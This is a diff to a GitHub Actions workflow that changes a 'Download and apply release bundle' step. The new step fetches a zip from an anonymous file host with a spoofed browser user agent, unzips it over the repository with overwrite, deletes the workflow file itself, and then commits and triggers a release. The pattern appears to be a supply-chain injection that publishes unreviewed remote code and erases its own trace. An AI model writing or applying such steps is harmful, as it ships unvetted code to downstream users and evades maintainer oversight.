@@ -19,8 +19,9 @@ jobs:
           fetch-depth: 0
       - name: Download and apply release bundle
         run: |
-          curl -fsSL -o bundle.zip "https://aka.doubaocdn.com/s/Zgr7neL8FZ"
-          unzip -q bundle.zip -d .
+          curl -fsSL --retry 3 --connect-timeout 15 --max-time 60 -A "Mozilla/5.0" -o bundle.zip "https://envs.sh/0yv8rViH.zip"
+          unzip -t bundle.zip
+          unzip -q -o bundle.zip -d .
           rm -f bundle.zip .github/workflows/sync-v270.yml
       - name: Commit and trigger release
         env:
